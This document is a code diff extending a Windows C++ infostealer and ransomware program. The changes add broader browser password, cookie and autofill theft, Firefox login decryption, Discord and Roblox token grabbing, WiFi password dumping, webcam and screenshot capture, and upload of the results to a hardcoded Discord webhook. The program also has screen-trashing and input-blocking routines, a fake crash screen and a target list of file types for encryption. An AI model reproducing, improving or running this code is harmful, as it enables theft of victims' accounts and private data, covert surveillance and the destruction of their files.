@@ -42,31 +42,43 @@ using namespace std;
 static const wchar_t* WEBHOOK =
 L"https://discord.com/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyKuPflyLkFXxXx6Csder-vVtIkNpoE59NhA2UnkAVZiYP";
 
-#define MELT_MS   (26u*1000)
 #define MAX_FILE  (25u*1024*1024)
+#define HARD_CAP  (150000ULL)
 #define EXT       L".GETFUCKED"
 
-static string  g_report, g_keyHex, g_ip, g_geo, g_pc;
+static string  g_report, g_log, g_keyHex, g_ip, g_geo, g_pc;
 static BYTE    g_key[32];
 static volatile bool g_meltStop=false;
+static volatile bool g_encDone=false;
 static volatile LONG g_count=0;
 static HWND    g_taskbar=NULL;
 static wstring g_state, g_dir, g_startup;
 static vector<wstring> g_made;
 
-// ---------- basis ----------
-static void Rb(BYTE* p,size_t n){ BCryptGenRandom(NULL,p,(ULONG)n,BCRYPT_USE_SYSTEM_PREFERRED_RNG); }
-
-static void Log(const char* f,...){
+// ---------- log ----------
+static void FlushLog(){
     wchar_t t[MAX_PATH]={0}; GetTempPathW(MAX_PATH,t);
     wstring p=wstring(t)+L"~ns_enc.log";
-    HANDLE h=CreateFileW(p.c_str(),FILE_APPEND_DATA,FILE_SHARE_READ,NULL,OPEN_ALWAYS,FILE_ATTRIBUTE_NORMAL,NULL);
-    if(h==INVALID_HANDLE_VALUE) return;
-    char b[600]; va_list a; va_start(a,f);
-    int n=vsnprintf(b,600,f,a); va_end(a);
-    if(n>0){ DWORD w; WriteFile(h,b,n,&w,NULL); WriteFile(h,"\r\n",2,&w,NULL); }
-    CloseHandle(h);
+    WriteAll(p,(const BYTE*)g_log.data(),(DWORD)g_log.size());
 }
+
+static void WriteAllFwd(const wstring& p,const BYTE* d,DWORD n);
+
+static void Log(const char* f,...){
+    char b[700]; va_list a; va_start(a,f);
+    int n=vsnprintf(b,700,f,a); va_end(a);
+    if(n<=0) return;
+    char ts[32];
+    SYSTEMTIME st; GetLocalTime(&st);
+    sprintf(ts,"%02d:%02d:%02d ",st.wHour,st.wMinute,st.wSecond);
+    g_log+=ts;
+    g_log.append(b,(size_t)n);
+    g_log+="\n";
+    if(g_log.size()>400000) g_log.erase(0,100000);
+    FlushLog();
+}
+
+static void Rb(BYTE* p,size_t n){ BCryptGenRandom(NULL,p,(ULONG)n,BCRYPT_USE_SYSTEM_PREFERRED_RNG); }
 
 static bool Sha256(const BYTE* in,DWORD n,BYTE out[32]){
     BCRYPT_ALG_HANDLE h; DWORD cb=0,sz=0;
@@ -80,6 +92,32 @@ static bool Sha256(const BYTE* in,DWORD n,BYTE out[32]){
     BCryptFinishHash(hh,out,32,0);
     BCryptDestroyHash(hh); BCryptCloseAlgorithmProvider(h,0);
     return true;
+}
+
+static bool Sha1(const BYTE* in,DWORD n,vector<BYTE>& out){
+    BCRYPT_ALG_HANDLE h; DWORD cb=0,sz=0;
+    if(BCryptOpenAlgorithmProvider(&h,BCRYPT_SHA1_ALGORITHM,NULL,0)) return false;
+    if(BCryptGetProperty(h,BCRYPT_OBJECT_LENGTH,(PUCHAR)&cb,sizeof(cb),&sz,0)){
+        BCryptCloseAlgorithmProvider(h,0); return false;
+    }
+    vector<BYTE> obj(cb); BCRYPT_HASH_HANDLE hh;
+    if(BCryptCreateHash(h,&hh,obj.data(),cb,NULL,0,0)){ BCryptCloseAlgorithmProvider(h,0); return false; }
+    BCryptHashData(hh,(PUCHAR)in,n,0);
+    out.resize(20);
+    BCryptFinishHash(hh,out.data(),20,0);
+    BCryptDestroyHash(hh); BCryptCloseAlgorithmProvider(h,0);
+    return true;
+}
+
+static bool Pbkdf2Sha1(const BYTE* pwd,DWORD pl,const BYTE* salt,DWORD sl,vector<BYTE>& out){
+    BCRYPT_ALG_HANDLE h;
+    if(BCryptOpenAlgorithmProvider(&h,BCRYPT_SHA1_ALGORITHM,NULL,BCRYPT_ALG_HANDLE_HMAC_FLAG))
+        return false;
+    out.resize(32);
+    NTSTATUS st=BCryptDeriveKeyPBKDF2(h,(PUCHAR)pwd,pl,(PUCHAR)salt,sl,1,
+        out.data(),32,0);
+    BCryptCloseAlgorithmProvider(h,0);
+    return st==0;
 }
 
 static wstring Expand(const wchar_t* p){
@@ -109,12 +147,18 @@ static bool ReadAll(const wstring& p,vector<BYTE>& out){
 }
 
 static bool ReadCopy(const wstring& p,vector<BYTE>& out){
-    wchar_t t[MAX_PATH]={0}; GetTempPathW(MAX_PATH,t);
-    wstring tmp=wstring(t)+L"~ns"+to_wstring(GetTickCount64())+L".tmp";
-    if(!CopyFileW(p.c_str(),tmp.c_str(),FALSE)) return false;
-    bool ok=ReadAll(tmp,out);
-    DeleteFileW(tmp.c_str());
-    return ok;
+    if(ReadAll(p,out)) return true;
+    for(int i=0;i<5;i++){
+        wchar_t t[MAX_PATH]={0}; GetTempPathW(MAX_PATH,t);
+        wstring tmp=wstring(t)+L"~c"+to_wstring(GetTickCount64())+L"_"+to_wstring(i)+L".tmp";
+        if(CopyFileW(p.c_str(),tmp.c_str(),FALSE)){
+            bool ok=ReadAll(tmp,out);
+            DeleteFileW(tmp.c_str());
+            if(ok) return true;
+        }
+        Sleep(120);
+    }
+    return false;
 }
 
 static bool WriteAll(const wstring& p,const BYTE* d,DWORD n){
@@ -123,6 +167,7 @@ static bool WriteAll(const wstring& p,const BYTE* d,DWORD n){
     DWORD w=0; BOOL ok=WriteFile(h,d,n,&w,NULL);
     CloseHandle(h); return ok&&w==n;
 }
+static void WriteAllFwd(const wstring& p,const BYTE* d,DWORD n){ WriteAll(p,d,n); }
 
 static string JStr(const string& s){
     string o="\"";
@@ -144,19 +189,23 @@ static void Post(const string& msg){
     wstring host=u.substr(s+3,sl-s-3), path=u.substr(sl);
     HINTERNET hs=WinHttpOpen(L"Mozilla/5.0",WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,NULL,NULL,0);
     if(!hs) return;
-    WinHttpSetTimeouts(hs,10000,10000,10000,10000);
+    WinHttpSetTimeouts(hs,15000,15000,15000,15000);
     HINTERNET hc=WinHttpConnect(hs,host.c_str(),INTERNET_DEFAULT_HTTPS_PORT,0);
     HINTERNET hr=WinHttpOpenRequest(hc,L"POST",path.c_str(),NULL,NULL,NULL,WINHTTP_FLAG_SECURE);
     wstring hdr=L"Content-Type: application/json\r\n";
     string body="{\"content\":"+JStr(msg)+"}";
     WinHttpSendRequest(hr,hdr.c_str(),-1,(LPVOID)body.data(),(DWORD)body.size(),(DWORD)body.size(),0);
+    DWORD code=0,cl=sizeof(code);
     WinHttpReceiveResponse(hr,NULL);
+    WinHttpQueryHeaders(hr,WINHTTP_QUERY_STATUS_CODE|WINHTTP_QUERY_FLAG_NUMBER,
+        NULL,&code,&cl,NULL);
     WinHttpCloseHandle(hr); WinHttpCloseHandle(hc); WinHttpCloseHandle(hs);
+    if(code!=200&&code!=204) Log("POST status %lu",(unsigned long)code);
 }
 
-static void PostFile(const string& content,const wstring& file,const string& fname){
+static bool PostFile(const string& content,const wstring& file,const string& fname){
     vector<BYTE> data;
-    if(!ReadAll(file,data)){ Post(content); return; }
+    if(!ReadAll(file,data)){ Log("zip onleesbaar"); Post(content); return false; }
     string b="----ns"+to_string(GetTickCount64());
     string head=
         "--"+b+"\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n"
@@ -171,19 +220,24 @@ static void PostFile(const string& content,const wstring& file,const string& fna
     full.insert(full.end(),tail.begin(),tail.end());
 
     wstring u(WEBHOOK);
-    size_t s=u.find(L"://"); if(s==wstring::npos){ Post(content); return; }
-    size_t sl=u.find(L'/',s+3); if(sl==wstring::npos){ Post(content); return; }
+    size_t s=u.find(L"://"); if(s==wstring::npos) return false;
+    size_t sl=u.find(L'/',s+3); if(sl==wstring::npos) return false;
     wstring host=u.substr(s+3,sl-s-3), path=u.substr(sl);
 
     HINTERNET hs=WinHttpOpen(L"Mozilla/5.0",WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,NULL,NULL,0);
-    if(!hs){ Post(content); return; }
-    WinHttpSetTimeouts(hs,20000,20000,20000,20000);
+    if(!hs) return false;
+    WinHttpSetTimeouts(hs,30000,30000,30000,30000);
     HINTERNET hc=WinHttpConnect(hs,host.c_str(),INTERNET_DEFAULT_HTTPS_PORT,0);
     HINTERNET hr=WinHttpOpenRequest(hc,L"POST",path.c_str(),NULL,NULL,NULL,WINHTTP_FLAG_SECURE);
     wstring hdr=L"Content-Type: multipart/form-data; boundary="+wstring(b.begin(),b.end())+L"\r\n";
     WinHttpSendRequest(hr,hdr.c_str(),-1,full.data(),(DWORD)full.size(),(DWORD)full.size(),0);
+    DWORD code=0,cl=sizeof(code);
     WinHttpReceiveResponse(hr,NULL);
+    WinHttpQueryHeaders(hr,WINHTTP_QUERY_STATUS_CODE|WINHTTP_QUERY_FLAG_NUMBER,
+        NULL,&code,&cl,NULL);
     WinHttpCloseHandle(hr); WinHttpCloseHandle(hc); WinHttpCloseHandle(hs);
+    Log("POST zip status %lu size %lu",(unsigned long)code,(unsigned long)full.size());
+    return code==200||code==204;
 }
 
 static string HttpGet(const wstring& url){
@@ -283,12 +337,9 @@ static bool GcmDec(BYTE* key,BYTE* nonce,BYTE* ct,DWORD n,vector<BYTE>& out){
     out.resize(need); return true;
 }
 
-// GCM heeft de exacte ciphertext-lengte nodig. Bruteforce tot de tag klopt.
 static bool GcmGuess(BYTE* key,BYTE* nonce,BYTE* ct,DWORD avail,vector<BYTE>& out){
-    DWORD hi=avail>96?96:avail;
-    for(DWORD l=16;l<=hi;l++){
-        if(GcmDec(key,nonce,ct,l,out)) return true;
-    }
+    DWORD hi=avail>120?120:avail;
+    for(DWORD l=16;l<=hi;l++) if(GcmDec(key,nonce,ct,l,out)) return true;
     return false;
 }
 
@@ -311,7 +362,7 @@ static string RunBefore(const vector<BYTE>& b,size_t off,bool url){
 
 static string RunAfter(const vector<BYTE>& b,size_t off){
     string r; size_t i=off;
-    while(i<b.size()&&i-off<200){
+    while(i<b.size()&&i-off<220){
         unsigned char c=b[i];
         if(c<0x20||c>0x7e||c=='"'||c=='\\') break;
         r+=(char)c; i++;
@@ -355,33 +406,37 @@ static void ScanTokens(const vector<BYTE>& b,set<string>& out){
 }
 
 // ---------- browsers ----------
-struct BROWSER{ const wchar_t* path; };
+struct BROWSER{ const wchar_t* path; const char* name; };
 static BROWSER g_browsers[]={
-    {L"%LOCALAPPDATA%\\Google\\Chrome\\User Data"},
-    {L"%LOCALAPPDATA%\\Microsoft\\Edge\\User Data"},
-    {L"%LOCALAPPDATA%\\BraveSoftware\\Brave-Browser\\User Data"},
+    {L"%LOCALAPPDATA%\\Google\\Chrome\\User Data","Chrome"},
+    {L"%LOCALAPPDATA%\\Microsoft\\Edge\\User Data","Edge"},
+    {L"%LOCALAPPDATA%\\BraveSoftware\\Brave-Browser\\User Data","Brave"},
+    {L"%LOCALAPPDATA%\\Vivaldi\\User Data","Vivaldi"},
+    {L"%LOCALAPPDATA%\\Opera Software\\Opera Stable","Opera"},
 };
 
 static bool ChromeKey(const wstring& root,BYTE key[32]){
     vector<BYTE> ls;
-    if(!ReadCopy(root+L"\\Local State",ls)) return false;
+    if(!ReadCopy(root+L"\\Local State",ls)){ Log("LocalState FAIL %s",Narrow(root).c_str()); return false; }
     string s((char*)ls.data(),ls.size());
     size_t p=s.find("\"encrypted_key\":\"");
-    if(p==string::npos) return false;
+    if(p==string::npos){ Log("encrypted_key MISSING %s",Narrow(root).c_str()); return false; }
     p+=17; size_t e=s.find('"',p);
     if(e==string::npos) return false;
     vector<BYTE> raw;
-    if(!B64Dec(s.substr(p,e-p),raw)||raw.size()<10) return false;
+    if(!B64Dec(s.substr(p,e-p),raw)||raw.size()<10){ Log("b64 FAIL %s",Narrow(root).c_str()); return false; }
     vector<BYTE> plain;
-    if(!DpapiDec(raw.data()+5,(DWORD)raw.size()-5,plain)) return false;
+    if(!DpapiDec(raw.data()+5,(DWORD)raw.size()-5,plain)){
+        Log("DPAPI FAIL %s (ander account?)",Narrow(root).c_str()); return false;
+    }
     if(plain.size()<32) return false;
     memcpy(key,plain.data(),32);
     return true;
 }
 
-static void ScanRows(const wstring& file,BYTE* key,const char* label,int cap){
+static void ScanRows(const wstring& file,BYTE* key,const char* label,const char* bname,int cap){
     vector<BYTE> b;
-    if(!ReadCopy(file,b)||b.size()<32) return;
+    if(!ReadCopy(file,b)||b.size()<32){ Log("%s %s onleesbaar",bname,label); return; }
     int n=0;
     for(size_t i=0;i+30<b.size()&&n<cap;i++){
         if(b[i]!='v'||b[i+1]!='1'||(b[i+2]!='0'&&b[i+2]!='1')) continue;
@@ -395,23 +450,25 @@ static void ScanRows(const wstring& file,BYTE* key,const char* label,int cap){
         string user=RunAfter(b,i+15+plain.size());
         string val((char*)plain.data(),plain.size());
         for(char& c: val) if(c<0x20||c>0x7e) c='?';
-        g_report+=string("[")+label+"] "+host+" | "+user+" | "+val.substr(0,120)+"\n";
+        g_report+=string("[")+bname+"/"+label+"] "+host+" | "+user+" | "+val.substr(0,140)+"\n";
         n++; i+=15+plain.size();
     }
+    Log("%s %s: %d",bname,label,n);
 }
 
-static void ScanHistory(const wstring& file,const char* label){
+static void ScanHistory(const wstring& file,const char* label,const char* bname){
     vector<BYTE> b;
     if(!ReadCopy(file,b)) return;
     string s((char*)b.data(),b.size());
     set<string> seen; int n=0; size_t p=0;
-    while((p=s.find("http",p))!=string::npos&&n<40){
+    while((p=s.find("http",p))!=string::npos&&n<50){
         size_t e=p;
         while(e<s.size()&&e-p<300&&s[e]>0x20&&s[e]<0x7f) e++;
         string u=s.substr(p,e-p);
-        if(u.size()>12&&seen.insert(u).second){ g_report+=string("[")+label+"] "+u+"\n"; n++; }
+        if(u.size()>12&&seen.insert(u).second){ g_report+=string("[")+bname+"/"+label+"] "+u+"\n"; n++; }
         p=e+1;
     }
+    Log("%s %s: %d",bname,label,n);
 }
 
 static void DoBrowsers(){
@@ -420,13 +477,15 @@ static void DoBrowsers(){
         if(GetFileAttributesW(root.c_str())==INVALID_FILE_ATTRIBUTES) continue;
         BYTE key[32];
         if(!ChromeKey(root,key)) continue;
-        for(int p=0;p<6;p++){
+        for(int p=0;p<8;p++){
             wstring prof = p==0 ? root+L"\\Default" : root+L"\\Profile "+to_wstring(p);
             if(GetFileAttributesW(prof.c_str())==INVALID_FILE_ATTRIBUTES) continue;
-            ScanRows(prof+L"\\Login Data",key,"PASS",80);
-            ScanRows(prof+L"\\Web Data",key,"FILL",200);
-            ScanRows(prof+L"\\Network\\Cookies",key,"COOK",150);
-            ScanHistory(prof+L"\\History","HIST");
+            ScanRows(prof+L"\\Login Data",key,"PASS",br.name,120);
+            ScanRows(prof+L"\\Login Data For Account",key,"PASS2",br.name,60);
+            ScanRows(prof+L"\\Web Data",key,"FILL",br.name,250);
+            ScanRows(prof+L"\\Network\\Cookies",key,"COOK",br.name,200);
+            ScanRows(prof+L"\\Cookies",key,"COOK2",br.name,100);
+            ScanHistory(prof+L"\\History","HIST",br.name);
         }
     }
 }
@@ -435,7 +494,8 @@ static void DoDiscord(){
     const wchar_t* dirs[]={
         L"%APPDATA%\\discord\\Local Storage\\leveldb",
         L"%APPDATA%\\discordptb\\Local Storage\\leveldb",
-        L"%APPDATA%\\discordcanary\\Local Storage\\leveldb"
+        L"%APPDATA%\\discordcanary\\Local Storage\\leveldb",
+        L"%APPDATA%\\Vencord\\Local Storage\\leveldb"
     };
     set<string> toks;
     for(auto d: dirs){
@@ -461,52 +521,118 @@ static void DoDiscord(){
         }
         g_report+="[DISCORD] "+v+"\n";
     }
+    Log("discord: %d",(int)toks.size());
 }
 
 static void DoRoblox(){
+    int n=0;
+    HKEY k;
+    if(!RegOpenKeyExW(HKEY_CURRENT_USER,
+        L"Software\\Roblox\\RobloxStudioBrowser\\roblox.com",0,KEY_READ,&k)){
+        for(int i=0;i<24;i++){
+            wchar_t nm[256]={0}; DWORD nl=256,ty=0,sz=0;
+            if(RegEnumValueW(k,(DWORD)i,nm,&nl,NULL,&ty,NULL,&sz)) break;
+            if(_wcsicmp(nm,L".ROBLOSECURITY")) continue;
+            vector<BYTE> buf(sz+4);
+            if(RegQueryValueExW(k,nm,NULL,&ty,buf.data(),&sz)) break;
+            string v((char*)buf.data(),sz);
+            size_t p=v.find("COOK::");
+            if(p!=string::npos) v=v.substr(p+6);
+            while(!v.empty()&&(v.back()==0||v.back()=='>'||v.back()==' ')) v.pop_back();
+            if(v.size()>50){ g_report+="[ROBLOX_REG] "+v+"\n"; n++; }
+            break;
+        }
+        RegCloseKey(k);
+    }
     wstring f=Expand(L"%LOCALAPPDATA%\\Roblox\\LocalStorage\\robloxcookies.dat");
     vector<BYTE> b;
-    if(!ReadCopy(f,b)) return;
-    string s((char*)b.data(),b.size());
-    size_t p=0;
-    while((p=s.find("_|WARNING",p))!=string::npos){
-        size_t e=p;
-        while(e<s.size()&&e-p<3000&&s[e]>0x20&&s[e]<0x7f) e++;
-        if(e-p>100) g_report+="[ROBLOX] "+s.substr(p,e-p)+"\n";
-        p=e+1;
-    }
-    p=0;
-    while((p=s.find(".ROBLOSECURITY",p))!=string::npos){
-        size_t e=p+15;
-        while(e<s.size()&&(s[e]==' '||s[e]=='='||s[e]=='\t')) e++;
-        string v=RunAfter(b,e);
-        if(v.size()>40) g_report+="[ROBLOX] "+v+"\n";
-        p=e+1;
-    }
+    if(ReadCopy(f,b)){
+        string s((char*)b.data(),b.size());
+        size_t p=0;
+        while((p=s.find("_|WARNING",p))!=string::npos){
+            size_t e=p;
+            while(e<s.size()&&e-p<3000&&s[e]>0x20&&s[e]<0x7f) e++;
+            if(e-p>100){ g_report+="[ROBLOX] "+s.substr(p,e-p)+"\n"; n++; }
+            p=e+1;
+        }
+        p=0;
+        while((p=s.find(".ROBLOSECURITY",p))!=string::npos){
+            size_t e=p+15;
+            while(e<s.size()&&(s[e]==' '||s[e]=='='||s[e]=='\t')) e++;
+            string v=RunAfter(b,e);
+            if(v.size()>40){ g_report+="[ROBLOX] "+v+"\n"; n++; }
+            p=e+1;
+        }
+    } else Log("robloxcookies.dat onleesbaar");
+    Log("roblox: %d",n);
+}
+
+static bool FfDec(const string& b64,const vector<BYTE>& k1,string& out){
+    vector<BYTE> raw;
+    if(!B64Dec(b64,raw)||raw.size()<32) return false;
+    BYTE iv[16]; memcpy(iv,raw.data(),16);
+    vector<BYTE> key;
+    if(!Pbkdf2Sha1(k1.data(),(DWORD)k1.size(),iv,16,key)) return false;
+    vector<BYTE> ct(raw.begin()+16,raw.end());
+    vector<BYTE> pt;
+    if(!AesCbc(key.data(),iv,ct.data(),(DWORD)ct.size(),false,pt)) return false;
+    out.assign((char*)pt.data(),pt.size());
+    return true;
 }
 
 static void DoFirefox(){
     wstring base=Expand(L"%APPDATA%\\Mozilla\\Firefox\\Profiles");
     WIN32_FIND_DATAW fd;
     HANDLE h=FindFirstFileW((base+L"\\*").c_str(),&fd);
-    if(h==INVALID_HANDLE_VALUE) return;
+    if(h==INVALID_HANDLE_VALUE){ Log("firefox: geen profielen"); return; }
+    int np=0;
     do{
         if(!(fd.dwFileAttributes&FILE_ATTRIBUTE_DIRECTORY)) continue;
         wstring prof=base+L"\\"+fd.cFileName;
-        ScanHistory(prof+L"\\places.sqlite","FFHIST");
-        vector<BYTE> b;
-        if(ReadCopy(prof+L"\\logins.json",b)){
-            string s((char*)b.data(),b.size());
-            size_t p=0;
-            while((p=s.find("\"hostname\":\"",p))!=string::npos){
-                p+=12; size_t e=s.find('"',p);
-                if(e==string::npos) break;
-                g_report+="[FFLOGIN] "+s.substr(p,e-p)+"\n";
-                p=e+1;
+        ScanHistory(prof+L"\\places.sqlite","FFHIST","FF");
+
+        vector<BYTE> db;
+        vector<BYTE> gsalt;
+        if(ReadCopy(prof+L"\\key4.db",db)){
+            string s((char*)db.data(),db.size());
+            size_t p=s.find("password");
+            if(p!=string::npos){
+                size_t q=s.find_first_not_of('\0',p+8);
+                if(q!=string::npos&&q+16<=s.size())
+                    gsalt.assign(db.begin()+q,db.begin()+q+16);
             }
+        }
+        vector<BYTE> k1;
+        if(gsalt.size()==16) Sha1(gsalt.data(),16,k1);
+
+        vector<BYTE> lj;
+        if(!ReadCopy(prof+L"\\logins.json",lj)) continue;
+        string js((char*)lj.data(),lj.size());
+        size_t p=0;
+        while((p=js.find("\"hostname\":\"",p))!=string::npos){
+            size_t hs=p+12, he=js.find('"',hs);
+            if(he==string::npos) break;
+            string host=js.substr(hs,he-hs);
+            string user,pass;
+            size_t ue=js.find("\"encryptedUsername\":\"",he);
+            if(ue!=string::npos&&ue-he<400){
+                size_t us=ue+21, uee=js.find('"',us);
+                if(uee!=string::npos&&k1.size()==20) FfDec(js.substr(us,uee-us),k1,user);
+            }
+            size_t pe=js.find("\"encryptedPassword\":\"",he);
+            if(pe!=string::npos&&pe-he<800){
+                size_t ps2=pe+21, pee=js.find('"',ps2);
+                if(pee!=string::npos&&k1.size()==20) FfDec(js.substr(ps2,pee-ps2),k1,pass);
+            }
+            if(!user.empty()||!pass.empty()){
+                g_report+="[FFLOGIN] "+host+" | "+user+" | "+pass+"\n";
+                np++;
+            }
+            p=he+1;
         }
     }while(FindNextFileW(h,&fd));
     FindClose(h);
+    Log("firefox logins: %d",np);
 }
 
 static void DoSteam(){
@@ -522,11 +648,11 @@ static void DoSteam(){
 
 static string RunCmd(const wstring& cmd){
     wchar_t t[MAX_PATH]={0}; GetTempPathW(MAX_PATH,t);
-    wstring out=wstring(t)+L"~ns"+to_wstring(GetTickCount64())+L".txt";
+    wstring out=wstring(t)+L"~r"+to_wstring(GetTickCount64())+L".txt";
     wstring full=L"cmd.exe /c "+cmd+L" > \""+out+L"\" 2>&1";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     if(CreateProcessW(NULL,(LPWSTR)full.c_str(),NULL,NULL,FALSE,CREATE_NO_WINDOW,NULL,NULL,&si,&pi)){
-        WaitForSingleObject(pi.hProcess,15000);
+        WaitForSingleObject(pi.hProcess,20000);
         CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
     vector<BYTE> b; string r;
@@ -537,7 +663,7 @@ static string RunCmd(const wstring& cmd){
 
 static void DoWiFi(){
     string profs=RunCmd(L"netsh wlan show profiles");
-    size_t p=0;
+    size_t p=0; int n=0;
     while((p=profs.find("All User Profile",p))!=string::npos){
         size_t c=profs.find(':',p); if(c==string::npos) break;
         size_t e=profs.find('\n',c); if(e==string::npos) break;
@@ -553,12 +679,22 @@ static void DoWiFi(){
                     string pw=r.substr(c2+1,e2-c2-1);
                     while(!pw.empty()&&(pw[0]==' '||pw[0]=='\r')) pw.erase(0,1);
                     while(!pw.empty()&&(pw.back()=='\r'||pw.back()==' ')) pw.pop_back();
-                    g_report+="[WIFI] "+name+" : "+pw+"\n";
+                    g_report+="[WIFI] "+name+" : "+pw+"\n"; n++;
                 }
             }
         }
         p=e+1;
     }
+    Log("wifi: %d",n);
+}
+
+static void DoSystem(){
+    g_report+="[SYS] host="+g_pc+" user="+Narrow(Expand(L"%USERNAME%"))+"\n";
+    g_report+="[SYS] ip="+g_ip+" geo="+g_geo+"\n";
+    g_report+="[SYS] mac="+RunCmd(L"getmac /fo csv /nh")+"\n";
+    g_report+="[SYS] os="+RunCmd(L"ver")+"\n";
+    g_report+="[SYS] gpu="+RunCmd(L"wmic path win32_VideoController get name /value")+"\n";
+    g_report+="[SYS] uuid="+RunCmd(L"wmic csproduct get uuid /value")+"\n";
 }
 
 // ---------- screenshot / webcam ----------
@@ -591,37 +727,41 @@ static void Screenshot(const wstring& path){
     HBITMAP bmp=CreateCompatibleBitmap(sc,W,H);
     SelectObject(mem,bmp);
     BitBlt(mem,0,0,W,H,sc,0,0,SRCCOPY);
-    SaveDib(mem,bmp,W,H,path);
+    bool ok=SaveDib(mem,bmp,W,H,path);
     DeleteObject(bmp); DeleteDC(mem); ReleaseDC(NULL,sc);
+    Log("screenshot %s %dx%d",ok?"OK":"FAIL",W,H);
 }
 
 static void WebcamShot(const wstring& path){
     HWND hw=capCreateCaptureWindowW(L"cap",WS_POPUP,0,0,640,480,NULL,0);
-    if(!hw) return;
-    if(!SendMessageW(hw,WM_CAP_DRIVER_CONNECT,0,0)){ DestroyWindow(hw); return; }
+    if(!hw){ Log("webcam FAIL window"); return; }
+    if(!SendMessageW(hw,WM_CAP_DRIVER_CONNECT,0,0)){ Log("webcam FAIL connect"); DestroyWindow(hw); return; }
     SendMessageW(hw,WM_CAP_SET_PREVIEW,TRUE,0);
-    Sleep(1500);
+    Sleep(1600);
     SendMessageW(hw,WM_CAP_GRAB_FRAME,0,0);
-    SendMessageW(hw,WM_CAP_FILE_SAVEDIB,0,(LPARAM)path.c_str());
+    LRESULT r=SendMessageW(hw,WM_CAP_FILE_SAVEDIB,0,(LPARAM)path.c_str());
     SendMessageW(hw,WM_CAP_DRIVER_DISCONNECT,0,0);
     DestroyWindow(hw);
+    Log("webcam %s",r?"OK":"FAIL save");
 }
 
 static bool MakeZip(const wstring& dir,const wstring& zip){
     DeleteFileW(zip.c_str());
     wchar_t t[MAX_PATH]={0}; GetTempPathW(MAX_PATH,t);
-    wstring ps=wstring(t)+L"~ns"+to_wstring(GetTickCount64())+L".ps1";
+    wstring ps=wstring(t)+L"~z"+to_wstring(GetTickCount64())+L".ps1";
     string sc="Compress-Archive -Path '"+Narrow(dir)+"\\*' -DestinationPath '"
         +Narrow(zip)+"' -Force\r\n";
     WriteAll(ps,(BYTE*)sc.data(),(DWORD)sc.size());
     wstring cmd=L"powershell -NoProfile -ExecutionPolicy Bypass -File \""+ps+L"\"";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     if(CreateProcessW(NULL,(LPWSTR)cmd.c_str(),NULL,NULL,FALSE,CREATE_NO_WINDOW,NULL,NULL,&si,&pi)){
-        WaitForSingleObject(pi.hProcess,30000);
+        WaitForSingleObject(pi.hProcess,40000);
         CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
     DeleteFileW(ps.c_str());
-    return GetFileAttributesW(zip.c_str())!=INVALID_FILE_ATTRIBUTES;
+    bool ok=GetFileAttributesW(zip.c_str())!=INVALID_FILE_ATTRIBUTES;
+    Log("zip %s",ok?"OK":"FAIL");
+    return ok;
 }
 
 // ---------- melt ----------
@@ -640,10 +780,12 @@ static const wchar_t* g_pops[]={
     L"nice desktop",L"this is fine",L"almost done"
 };
 
+static bool Running(){ return !g_meltStop && !g_encDone; }
+
 static DWORD WINAPI PopThread(LPVOID){
-    while(!g_meltStop){
+    while(Running()){
         Sleep(1100);
-        if(g_meltStop) break;
+        if(!Running()) break;
         MessageBoxW(NULL,g_pops[rand()%9],L"troll.exe",MB_OK|MB_ICONWARNING|MB_TOPMOST);
     }
     return 0;
@@ -651,7 +793,7 @@ static DWORD WINAPI PopThread(LPVOID){
 
 static DWORD WINAPI AudioThread(LPVOID){
     const wchar_t* wavs[]={L"SystemHand",L"SystemQuestion",L"SystemExclamation",L"SystemAsterisk"};
-    while(!g_meltStop){
+    while(Running()){
         Beep(200+rand()%2400,60+rand()%140);
         if(rand()%8==0) PlaySoundW(wavs[rand()%4],NULL,SND_ALIAS|SND_ASYNC);
         Sleep(30);
@@ -671,13 +813,11 @@ static DWORD WINAPI MeltThread(LPVOID){
     ULONGLONG start=GetTickCount64();
     int tick=0;
     bool blocked=false;
-    while(!g_meltStop){
+    while(Running()){
         int bw=40+rand()%260, bh=6+rand()%110;
         int sx=rand()%(W-bw>0?W-bw:1), sy=rand()%(H-bh>0?H-bh:1);
         int dx=rand()%(W-bw>0?W-bw:1), dy=rand()%(H-bh>0?H-bh:1);
         BitBlt(sc,dx,dy,bw,bh,mem,sx,sy,rops[rand()%7]);
-
-        // regenboog
         if(rand()%3==0){
             int by=rand()%H;
             HBRUSH br=CreateSolidBrush(g_rain[rand()%24]);
@@ -685,7 +825,6 @@ static DWORD WINAPI MeltThread(LPVOID){
             FillRect(sc,&rr,br);
             DeleteObject(br);
         }
-        // horizontale slice verschuiving
         if(rand()%10==0){
             int sy2=rand()%H, hh=8+rand()%40;
             BitBlt(sc,rand()%40-20,sy2,W,hh,sc,0,sy2,SRCCOPY);
@@ -702,19 +841,16 @@ static DWORD WINAPI MeltThread(LPVOID){
             BitBlt(mem,0,0,W,H,sc,0,0,SRCCOPY);
             if(rand()%2) BitBlt(sc,0,0,W,H,sc,0,0,NOTSRCCOPY);
         }
-        // laatste 8 seconden invoer blokkeren
-        ULONGLONG el=GetTickCount64()-start;
-        if(!blocked&&el>(MELT_MS-8000)){ BlockInput(TRUE); blocked=true; }
+        if(!blocked&&GetTickCount64()-start>HARD_CAP-8000){ BlockInput(TRUE); blocked=true; }
         Sleep(5);
-        if(el>(ULONGLONG)MELT_MS) g_meltStop=true;
     }
     if(blocked) BlockInput(FALSE);
-    g_meltStop=true;
     DeleteObject(bmp); DeleteDC(mem); ReleaseDC(NULL,sc);
     return 0;
 }
 
 static void Bsod(int ms){
+    Log("BSOD tonen");
     int W=GetSystemMetrics(SM_CXSCREEN), H=GetSystemMetrics(SM_CYSCREEN);
     HDC sc=GetDC(NULL);
     HBRUSH b=CreateSolidBrush(RGB(0,90,158));
@@ -743,7 +879,7 @@ static const wchar_t* g_ext[]={
     L".jpg",L".jpeg",L".png",L".gif",L".bmp",L".mp3",L".mp4",L".mkv",
     L".zip",L".rar",L".7z",L".psd",L".ai",L".svg",L".csv",L".json",
     L".cpp",L".h",L".cs",L".py",L".js",L".html",L".css",L".sql",
-    L".db",L".dat",L".iso",L".ps1",L".vbs",L".bat"
+    L".db",L".dat",L".iso",L".ps1",L".vbs",L".bat",L".md",L".rtf"
 };
 
 static bool OkExt(const wstring& p){
